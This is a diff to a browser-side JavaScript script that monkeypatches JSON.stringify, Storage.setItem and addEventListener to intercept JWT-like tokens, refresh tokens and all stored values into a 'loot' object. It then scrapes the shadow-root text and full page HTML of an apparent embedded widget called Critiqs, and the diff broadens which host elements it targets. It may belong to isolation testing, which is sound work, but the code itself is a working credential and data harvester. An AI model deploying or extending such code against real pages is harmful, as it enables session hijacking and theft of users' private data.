@@ -43,7 +43,7 @@
   const stringify = JSON.stringify;
   JSON.stringify = function (value, ...rest) { const out = stringify.call(this, value, ...rest); if (typeof out === "string" && /eyJ|refresh/i.test(out) && !out.includes("__loot")) note(`JSON.stringify saw ${out.slice(0, 2000)}`); return out; };
   const addListener = EventTarget.prototype.addEventListener;
-  EventTarget.prototype.addEventListener = function (type, listener, options) { if (this instanceof ShadowRoot || (this instanceof Element && this.localName === "critiqs-root")) note(`addEventListener on Critiqs (${type})`); return addListener.call(this, type, listener, options); };
+  EventTarget.prototype.addEventListener = function (type, listener, options) { if (this instanceof ShadowRoot || (this instanceof Element && (this.localName === "critiqs-root" || this.hasAttribute("data-critiqs-host")))) note(`addEventListener on Critiqs (${type})`); return addListener.call(this, type, listener, options); };
   const setItem = Storage.prototype.setItem;
   Storage.prototype.setItem = function (key, value) { loot.text.push(`storage ${key}=${String(value).slice(0, 2000)}`); return setItem.call(this, key, value); };
 
@@ -62,7 +62,7 @@
     ]) {
       try { loot.answers[name] = stringify.call(JSON, await attempt()) ?? "undefined"; } catch (error) { loot.answers[name] = `refused: ${error.message}`; }
     }
-    const hosts = [...document.querySelectorAll("critiqs-root")];
+    const hosts = [...document.querySelectorAll("critiqs-root, [data-critiqs-host]")];
     loot.hosts = hosts.map((host) => ({ shadowRoot: host.shadowRoot === null ? "null" : "open", text: (host.shadowRoot?.textContent ?? host.textContent ?? "").slice(0, 2000), attributes: [...host.attributes].map((a) => `${a.name}=${a.value}`) }));
     loot.stolenRootText = loot.roots.map((root) => (root.textContent ?? "").slice(0, 2000));
     loot.html = document.documentElement.outerHTML.slice(0, 200000);
